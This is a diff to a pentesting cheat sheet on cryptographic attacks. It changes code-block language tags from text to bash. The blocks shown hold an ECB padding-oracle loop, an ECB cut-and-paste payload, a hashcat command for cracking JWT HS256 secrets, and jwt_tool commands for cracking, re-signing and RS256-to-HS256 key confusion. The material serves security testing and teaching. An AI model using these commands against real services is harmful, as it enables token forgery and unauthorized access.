@@ -70,7 +70,7 @@ payload = 'A'*16 + 'admin' + '\x0b'*11   # align target value to a block boundar
 {% endcode %}
 
 {% code title="ECB oracle of form Enc(attacker_input || secret)" overflow="wrap" %}
-```text
+```bash
 for b in range(256): send(prefix + bytes([b])); detect repeated ciphertext block
 ```
 {% endcode %}
@@ -118,19 +118,19 @@ Fix: use HMAC-SHA256(key, msg) instead of H(key||msg)
 {% endcode %}
 
 {% code title="HS256 tokens with guessable/short secrets" overflow="wrap" %}
-```text
+```bash
 hashcat -a 0 -m 16500 jwt.txt wordlist.txt
 ```
 {% endcode %}
 
 {% code title="All-in-one JWT auditing" overflow="wrap" %}
-```text
+```bash
 jwt_tool $JWT -C -d wordlist.txt   # then  jwt_tool $JWT -S hs256 -p "secret"
 ```
 {% endcode %}
 
 {% code title="Server uses one verify call for both RSA and HMAC; public key obtainable" overflow="wrap" %}
-```text
+```bash
 jwt_tool $JWT -X k -pk public.pem   (RS256 -> HS256 confusion)
 ```
 {% endcode %}
